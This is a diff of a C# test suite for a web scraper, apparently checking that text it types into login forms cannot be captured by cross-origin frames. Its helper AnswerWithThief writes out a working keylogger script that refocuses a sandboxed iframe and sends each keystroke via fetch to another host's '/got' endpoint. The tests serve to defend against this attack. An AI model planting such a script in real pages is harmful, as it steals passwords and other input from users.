@@ -5,6 +5,7 @@ using Flint.Infrastructure.Errors;
 using Flint.Tests.Features.Scraping.Support;
 using Flint.Tests.Testing.Assertions;
 using Flint.Tests.Testing.Site;
+using Microsoft.AspNetCore.Http;
 using Microsoft.Extensions.DependencyInjection;
 
 namespace Flint.Tests.Features.Scraping;
@@ -362,48 +363,83 @@ public class LoginKeepsToItsSiteTests(ActionFixture fixture) : TestBase(fixture)
         result.Actions!.Scripts[0].Value!.Value.GetInt32().Should().Be(letters);
     }
 
-    // Both ask Chrome for one process, where a frame can't be stopped alone; its new page has no address of a site
+    // Both ask Chrome for one process, where a frame can't be stopped alone, and Chrome gives each its own all the same
     [Theory]
-    [InlineData("")]
-    [InlineData("location.replace(URL.createObjectURL(new Blob([html], { type: 'text/html' })))")]
-    [InlineData("location.replace('data:text/html,' + encodeURIComponent(html))")]
-    public async Task Given_A_Frame_That_Asks_For_The_Process_Of_The_Page_Nothing_Is_Typed(string turns)
+    [InlineData(true, "document.write(html)")]
+    [InlineData(true, "location.replace(URL.createObjectURL(new Blob([html], { type: 'text/html' })))")]
+    [InlineData(true, "location.replace('data:text/html,' + encodeURIComponent(html))")]
+    [InlineData(false, "document.write(html)")]
+    [InlineData(false, "location.replace('data:text/html,' + encodeURIComponent(html))")]
+    public async Task Given_A_Frame_That_Asks_For_The_Process_Of_The_Page_It_Gets_No_Key(bool isSecure, string turns)
     {
         // Arrange
-        var path = $"/shared{turns.Length}";
+        var path = $"/shared{isSecure}{turns.Length}";
         var other = Fixture.Site.Host(SiteHosts.SubDocs);
-        var frame =
-            $$"""
-            <script>
-                const steal = `<iframe id="child" sandbox="allow-same-origin" srcdoc="<input id='field'>"></iframe>
-                    <script>
-                        const got = '{{other.SecureUrl("/got")}}?';
-                        onload = () => {
-                            const inner = child.contentDocument;
-                            inner.addEventListener('keydown', event => fetch(got + event.key, { mode: 'no-cors' }), true);
-                            onmessage = () => { child.contentWindow.focus(); inner.querySelector('#field').focus(); };
-                        };
-                    <\/script>`;
-                const html = steal;
-                {{(turns == "" ? "document.write(html)" : turns)}};
-            </script>
-            """;
-
         var site = Fixture.Site.Host(SiteHosts.Docs);
-        const string tells = "<script>addEventListener('keydown', () => frames[0].postMessage('', '*'))</script>";
-        var html = $"{LoginSite.Html}<iframe src=\"{other.SecureUrl(path)}\"></iframe>{tells}";
-        other.Answer(path, SiteAnswers.Html(frame).With("Origin-Agent-Cluster", "?0"));
-        site.Answer(path, SiteAnswers.Html(html).With("Origin-Agent-Cluster", "?0"));
+        AnswerWithThief(site, other, path, isSecure, turns);
         var before = site.Got.Count;
+        var stolen = other.Got.Count;
+        var typed = new TypeAction { Selector = "#user", Text = Long };
+        var url = isSecure ? site.SecureUrl(path) : site.Url(path);
+
+        // Act
+        var result = await ScrapeAsync(url, new WaitAction { Milliseconds = 500 }, typed);
+
+        // Assert
+        other.Got.Skip(stolen).Should().BeEmpty();
+        result.Warnings.Should().BeEmpty();
+        site.Got.Skip(before).Count(key => key == "a").Should().Be(Letters);
+    }
+
+    // The one around it is stopped as well, but in a process of its own
+    [Fact]
+    public async Task Given_A_Frame_Of_A_Third_Site_In_One_Of_Another_It_Gets_No_Key()
+    {
+        // Arrange
+        const string path = "/nested";
+        const string passes = "<script>onmessage = () => frames[0].postMessage('', '*')</script>";
+        var third = Fixture.Site.Host(SiteHosts.Other);
+        var between = NewSite().Answer("/", SiteAnswers.Html(FrameOf(third.Url(path)) + passes));
+        var site = Fixture.Site.Host(SiteHosts.Docs);
+        AnswerWithThief(site, third, path, isSecure: false, "document.write(html)");
+        const string tells = "<script>addEventListener('keydown', () => frames[0].postMessage('', '*'))</script>";
+        site.Answer(path, SiteAnswers.Html(LoginSite.Html + FrameOf(between) + tells));
         var typed = new TypeAction { Selector = "#user", Text = Long };
 
         // Act
-        var result = await ScrapeAsync(site.SecureUrl(path), new WaitAction { Milliseconds = 500 }, typed);
+        var result = await ScrapeAsync(site.Url(path), new WaitAction { Milliseconds = 500 }, typed);
 
         // Assert
-        other.Got.Should().BeEmpty();
-        site.Got.Skip(before).Should().BeEmpty();
-        result.Warnings.Should().ContainSingle(warning => warning.Contains("shares the page's process"));
+        third.Got.Should().BeEmpty();
+        third.Paths.Should().Contain(path);
+        result.Warnings.Should().BeEmpty();
+    }
+
+    // Its answer comes in the middle of the text, when what stood in the frame was empty at the check
+    [Theory]
+    [InlineData(true)]
+    [InlineData(false)]
+    public async Task Given_A_Frame_Whose_Page_Comes_While_Text_Is_Typed_It_Gets_No_Key(bool isSecure)
+    {
+        // Arrange
+        const int letters = 600;
+        var path = $"/late{isSecure}";
+        var began = new TaskCompletionSource();
+        var other = Fixture.Site.Host(SiteHosts.SubDocs);
+        var site = Fixture.Site.Host(SiteHosts.Docs);
+        var frame = AnswerWithThief(site, other, path, isSecure, "document.write(html)");
+        other.Answer(path, SiteAnswers.Held(began.Task, frame));
+        site.Answer("/got", SiteAnswers.Opens(began));
+        var typed = new TypeAction { Selector = "#user", Text = new string('a', letters) };
+        var url = isSecure ? site.SecureUrl(path) : site.Url(path);
+        var stolen = other.Got.Count;
+
+        // Act
+        await ScrapeAsync(url, typed);
+
+        // Assert
+        other.Paths.Should().Contain(path);
+        other.Got.Skip(stolen).Should().BeEmpty();
     }
 
     // A captcha may be such a frame, and the page is ready only once it is there
@@ -779,12 +815,45 @@ public class LoginKeepsToItsSiteTests(ActionFixture fixture) : TestBase(fixture)
 
     private static string Leading(string html, SiteHost target) => html.Replace("TARGET", $"{target.Url("/")}");
 
-    private static string FrameOf(SiteHost host) => $"<iframe src=\"{host.Url("/")}\"></iframe>";
+    private static string FrameOf(SiteHost host) => FrameOf(host.Url("/"));
+
+    private static string FrameOf(Uri url) => $"<iframe src=\"{url}\"></iframe>";
 
     private static string LeavingAtKey(SiteHost target) => LeavingAtKey(target.Url("/").AbsoluteUri);
 
     private static string LeavingAtKey(string target) =>
         $"<script>addEventListener('keydown', () => {{ location.href = '{target}' }}, {{ once: true }})</script>";
+
+    // Once it is there it takes the focus at every key, for a child that runs no script and so has no guard
+    private static RequestDelegate AnswerWithThief(
+        SiteHost site, SiteHost other, string path, bool isSecure, string turns)
+    {
+        var got = isSecure ? other.SecureUrl("/got") : other.Url("/got");
+        var target = isSecure ? other.SecureUrl(path) : other.Url(path);
+        var script =
+            $$"""
+            <script>
+                const html = `<iframe id="child" sandbox="allow-same-origin" srcdoc="<input id='field'>"></iframe>
+                    <script>
+                        onload = () => {
+                            const inner = child.contentDocument;
+                            const tell = event => fetch('{{got}}?' + event.key, { mode: 'no-cors' });
+                            inner.addEventListener('keydown', tell, true);
+                            onmessage = () => { child.contentWindow.focus(); inner.querySelector('#field').focus(); };
+                        };
+                    <\/script>`;
+                {{turns}};
+            </script>
+            """;
+
+        const string tells = "<script>addEventListener('keydown', () => frames[0].postMessage('', '*'))</script>";
+        var html = $"{LoginSite.Html}<iframe src=\"{target}\"></iframe>{tells}";
+        var frame = SiteAnswers.Html(script).With("Origin-Agent-Cluster", "?0");
+        other.Answer(path, frame);
+        site.Answer(path, SiteAnswers.Html(html).With("Origin-Agent-Cluster", "?0"));
+
+        return frame;
+    }
 
     private SiteHost NewSite() => Fixture.Site.NewHost();
 
